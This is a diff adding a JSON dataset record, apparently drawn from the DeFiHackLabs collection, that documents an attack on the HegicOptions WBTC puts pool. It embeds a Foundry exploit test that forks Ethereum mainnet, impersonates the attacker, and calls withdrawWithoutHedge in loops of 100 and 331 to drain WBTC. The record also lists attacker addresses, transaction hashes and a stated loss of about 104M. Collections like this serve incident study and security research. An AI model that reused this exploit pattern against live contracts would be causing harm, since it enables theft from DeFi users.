@@ -1,0 +1,22 @@
+{
+  "id": "defihack_20250201_hegicoptions",
+  "slug": "hegicoptions_smartcontractvu",
+  "vuln_type": "Smart-Contract-Vulnerability",
+  "protocol_name": "HegicOptions",
+  "attack_date": "2025-02-01",
+  "tags": [
+    "DeFiHackLabs",
+    "defihacklabs",
+    "real-attack",
+    "solidity"
+  ],
+  "attack_primitives": [],
+  "aliases": [],
+  "description": "Vulnerable Contract Code : https:etherscan.io/address/0x7094E706E75E13D1E0ea237f71A7C4511e9d270B#code",
+  "poc_template": "// SPDX-License-Identifier: UNLICENSED\npragma solidity ^0.8.15;\n\nimport \"forge-std/Test.sol\";\nimport \"../interface.sol\";\n\n// @KeyInfo - Total Lost : ~104M\n// Attacker : https://etherscan.io/address/0x4B53608fF0cE42cDF9Cf01D7d024C2c9ea1aA2e8\n// Attack Contract : https://etherscan.io/address/0xF51E888616a123875EAf7AFd4417fbc4111750f7\n// Vulnerable Contract : https://etherscan.io/address/0x7094E706E75E13D1E0ea237f71A7C4511e9d270B\n// Attack Tx 1: 0x260d5eb9151c565efda80466de2e7eee9c6bd4973d54ff68c8e045a26f62ea73\n// Attack Tx 2: 0x444854ee7e7570f146b64aa8a557ede82f326232e793873f0bbd04275fa7e54c\n\n\n// @Info\n// Vulnerable Contract Code : https://etherscan.io/address/0x7094E706E75E13D1E0ea237f71A7C4511e9d270B#code\n\n// @Analysis\n// Post-mortem : \n// Twitter Guy : \npragma solidity ^0.8.0;\n\ncontract HegicOptions is Test {\n    uint256 blocknumToForkFrom1 = 21912408;\n    uint256 blocknumToForkFrom2 = 21912423;\n    address constant victim_contract_address = 0x7094E706E75E13D1E0ea237f71A7C4511e9d270B;\n    address constant attacker_address = 0xF51E888616a123875EAf7AFd4417fbc4111750f7;\n    address constant wbtc_address = 0x2260FAC5E5542a773Aa44fBCfeDf7C193bc2C599;\n\n    IHegic_WBTC_ATM_Puts_Pool Hegic_WBTC_ATM_Puts_Pool;\n    IERC20 WBTC;\n\n    function setUp() public {\n        WBTC = IERC20(wbtc_address);\n        Hegic_WBTC_ATM_Puts_Pool = IHegic_WBTC_ATM_Puts_Pool(victim_contract_address);\n    }\n\n    function testExploit() public {\n        // The attacker initially deposited 0.0025 WBTC into the victim contract. \n        // Tx: 0x9c27d45c1daa943ce0b92a70ba5efa6ab34409b14b568146d2853c1ddaf14f82\n\n        vm.startPrank(attacker_address, attacker_address);\n        \n        // Attack Tx 1\n        vm.createSelectFork(\"mainnet\", blocknumToForkFrom1);\n        emit log_named_decimal_uint(\"[Begin] Attacker WBTC before Tx1\", WBTC.balanceOf(attacker_address), 8);\n        for (uint256 i = 0; i < 100; i++){\n            Hegic_WBTC_ATM_Puts_Pool.withdrawWithoutHedge(2);\n        }\n        emit log_named_decimal_uint(\"[End] Attacker WBTC after Tx1\", WBTC.balanceOf(attacker_address), 8);\n\n        // Between tx1 and tx2, the attacker had already withdraw the stolen WBTC from the attack contract. \n        // Tx: 0x722f67f6f9536fa6bbf4af447250e84b8b9270b66195059c9904a0e249543e80\n        \n        // Attack Tx 2\n        vm.createSelectFork(\"mainnet\", blocknumToForkFrom2);\n        emit log_named_decimal_uint(\"[Begin] Attacker WBTC before Tx2\", WBTC.balanceOf(attacker_address), 8);\n        for (uint256 i = 0; i < 331; i++){\n            Hegic_WBTC_ATM_Puts_Pool.withdrawWithoutHedge(2);\n        }\n        emit log_named_decimal_uint(\"[End] Attacker WBTC after Tx2\", WBTC.balanceOf(attacker_address), 8);\n        \n        vm.stopPrank();\n    }\n}\n\ninterface IHegic_WBTC_ATM_Puts_Pool {\n    function withdrawWithoutHedge(uint256 trancheID) external returns (uint256 amount);\n}",
+  "metadata": {
+    "source_repo": "DeFiHackLabs",
+    "sol_path": "src/test/2025-02/HegicOptions_exp.sol",
+    "is_unlisted": true
+  }
+}
